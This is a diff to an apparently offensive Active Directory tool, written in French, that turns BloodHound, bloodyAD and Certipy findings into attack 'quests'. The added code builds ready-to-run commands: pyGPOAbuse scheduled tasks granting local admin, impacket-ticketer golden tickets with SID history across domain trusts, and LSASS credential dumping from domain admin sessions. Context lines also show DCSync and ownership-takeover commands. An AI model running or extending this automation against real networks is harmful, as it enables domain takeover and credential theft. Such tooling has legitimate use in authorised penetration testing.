@@ -4,7 +4,9 @@ montré, croisé avec les comptes dont tu as un identifiant, devient des quêtes
 
 Les relations vont dans `adgraph.json` (à côté de state.json, qui resterait trop lourd) :
 
-- « bh » : nœuds et droits d'une collecte BloodHound (remplacés à chaque collecte) ;
+- « bh » : nœuds et droits d'une collecte BloodHound (remplacés à chaque collecte), avec en plus
+  les liens de GPO (quelle OU applique quelle GPO), les confiances de domaine et les sessions
+  ouvertes sur chaque machine ;
 - « writable » : ce que bloodyAD dit modifiable, par compte ;
 - « adcs » : les vulnérabilités ESC de la dernière analyse Certipy ;
 - « delegation » : les délégations Kerberos de la dernière analyse.
@@ -113,6 +115,10 @@ class Graph:
         self.nodes: dict[str, dict] = {k: dict(v) for k, v in (bh.get("nodes") or {}).items()}
         self.edges: dict[str, dict[tuple[str, str], None]] = {}    # dict : un ensemble qui garde l'ordre
         self.member_of: dict[str, list[str]] = {}
+        self._contains: dict[str, list[str]] = bh.get("contains") or {}
+        self._gplinks: dict[str, list] = bh.get("gplinks") or {}
+        self.trusts: list[dict] = bh.get("trusts") or []
+        self.sessions: list[list] = bh.get("sessions") or []
         by_dn = {n["dn"].lower(): k for k, n in self.nodes.items() if n.get("dn")}
         for src, right, dst in bh.get("edges") or []:
             if right == "MemberOf":
@@ -167,6 +173,23 @@ class Graph:
                     seen.append(g)
                     queue.append(g)
         return seen
+
+    def gpo_targets(self, gpo: str) -> list[str]:
+        """Machines sous le coup d'une GPO (ignore le blocage d'héritage et les filtres WMI/sécurité)."""
+        containers = [c for c, links in self._gplinks.items() if any(g == gpo for g, _ in links)]
+        seen: set[str] = set(containers)
+        queue: deque[str] = deque(containers)
+        out: list[str] = []
+        while queue and len(seen) < 5000:
+            for child in self._contains.get(queue.popleft(), []):
+                if child in seen:
+                    continue
+                seen.add(child)
+                if self.kind(child) == "computer":
+                    out.append(child)
+                elif self.kind(child) == "ou":
+                    queue.append(child)
+        return out
 
     def everyone(self) -> list[str]:
         return [k for k in set(self.edges) | set(self.nodes) if k.lower().endswith(_EVERYONE)]
@@ -280,6 +303,17 @@ def _abuse(ctx: _Ctx, actor: str, right: str, dst: str) -> tuple[str, str, str, 
             cmd = f"{b} set owner {_q(t)} {_q(me)} && {b} add genericAll {_q(t)} {_q(me)}"
         return ("Tu peux t'accorder DCSync sur le domaine, puis dumper tous les hashs avec secretsdump.",
                 cmd, "bloodyad-dcsync" if right == "WriteDacl" else "", {"ad_member": me})
+    if kind == "gpo":
+        targets = g.gpo_targets(dst)
+        where = f"{len(targets)} machine(s)" if targets else \
+            "au moins une machine (relance la collecte BloodHound pour les lister)"
+        grant = "" if right in ("GenericAll", "GenericWrite") else \
+            f"{b} set owner {_q(t)} {_q(me)} && {b} add genericAll {_q(t)} {_q(me)} && "
+        return (f"Tu contrôles cette GPO, appliquée à {where}. pyGPOAbuse peut y ajouter une tâche planifiée qui "
+                "te donne l'administration locale au prochain rafraîchissement (jusqu'à 90 min, ou force-le avec "
+                "gpupdate /force sur la cible).",
+                f"{grant}pygpoabuse.py {ctx.domain}/{_q(me)}:'<MDP>'@{ctx.dc} -gpo-id {dst.upper()} "
+                f"-command 'net localgroup administrators {_q(me)} /add'", "", {})
     if right in ("Owns", "WriteOwner"):
         return (f"Deviens propriétaire de {t}, puis accorde-toi le contrôle total dessus.",
                 f"{b} set owner {_q(t)} {_q(me)} && {b} add genericAll {_q(t)} {_q(me)}", "", {})
@@ -448,6 +482,34 @@ def quests(state, data: dict) -> list[dict]:
             out.append(_quest(f"deleg:{key}:uncons", "medium", f"Délégation non contrainte : {name}",
                               "Si tu prends cette machine, force un DC à s'y authentifier (PetitPotam, "
                               "PrinterBug) et récupère son TGT."))
+
+    # Confiances de domaine : celles où NOTRE domaine peut atteindre l'autre (Inbound/Bidirectional,
+    # vu depuis l'autre domaine ; voir ADDomainTrust.to_output côté BloodHound)
+    for tr in graph.trusts[:8]:
+        if tr.get("direction") not in ("Inbound", "Bidirectional"):
+            continue
+        sid_note = " Le filtrage SID est désactivé : un ticket forgé avec SID history franchit la confiance." \
+            if not tr.get("sidfilter") else ""
+        extra = f"{tr['target_sid']}-512" if tr.get("target_sid") else "<SID_DU_DOMAINE_CIBLE>-512"
+        out.append(_quest(f"trust:{tr.get('from')}:{tr.get('target')}", "medium",
+                          f"Confiance avec {tr.get('target')} ({tr.get('type')}, {tr.get('direction')})",
+                          "Avec le hash krbtgt de ce domaine, un ticket doré avec SID history donne les droits "
+                          f"d'administrateur du domaine sur {tr.get('target')}.{sid_note}",
+                          f"impacket-ticketer -nthash <HASH_KRBTGT> -domain-sid <SID_DU_DOMAINE> -domain "
+                          f"{ctx.domain} -extra-sid {extra} administrator"))
+
+    # Sessions d'administrateurs du domaine, vues dans la collecte
+    seen_sessions: set[tuple[str, str]] = set()
+    for comp, user, session_kind in graph.sessions[:300]:
+        if session_kind != "priv" or (comp, user) in seen_sessions:
+            continue
+        if any(graph.is_tier0(m) for m in graph.closure(user)):
+            seen_sessions.add((comp, user))
+            out.append(_quest(f"session:{comp}:{user}", "high",
+                              f"{graph.name(user)} (administrateur du domaine) a une session sur "
+                              f"{graph.name(comp)}",
+                              "Deviens administrateur local de cette machine, puis dump LSASS pour récupérer "
+                              "ses identifiants.", tool="secretsdump"))
 
     # Comptes à casser hors ligne, vus dans la collecte
     users = [(k, n) for k, n in graph.nodes.items() if n.get("type") == "user" and k not in ctx.secrets]
